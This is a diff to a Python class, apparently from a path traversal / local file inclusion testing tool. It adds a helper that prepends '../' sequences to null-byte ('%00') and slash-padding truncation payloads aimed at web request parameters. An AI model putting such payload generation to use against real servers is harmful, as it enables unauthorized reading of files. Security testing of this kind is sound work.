@@ -57,8 +57,15 @@ class SuffixTruncationTechnique(BaseTechnique):
 
         return None
 
+    def _traversal_prefix(self, cfg):
+        if cfg.found_move:
+            return '../' * cfg.found_move
+        return ''
+
     def _test_null_byte(self, entry, idx, parts, http_method, param_name, cfg, os_name):
-        null_payload = entry.path + '%00'
+        prefix = self._traversal_prefix(cfg)
+        base = prefix + entry.path.lstrip('/') if prefix else entry.path
+        null_payload = base + '%00'
         msg = f"testing null byte truncation on '{entry.path}'"
         if self._should_skip(msg):
             return None
@@ -101,11 +108,16 @@ class SuffixTruncationTechnique(BaseTechnique):
 
         self.logger.info(msg)
 
+        prefix = self._traversal_prefix(cfg)
+
         for length in range(high, low - 1, -1):
             if os_name == 'linux':
                 padded = self._pad_linux(entry.path, length)
             else:
                 padded = self._pad_windows(entry.path, length)
+
+            if prefix:
+                padded = prefix + padded
 
             self.logger.debug(
                 f"testing truncation with {length} slashes on '{entry.path}'")
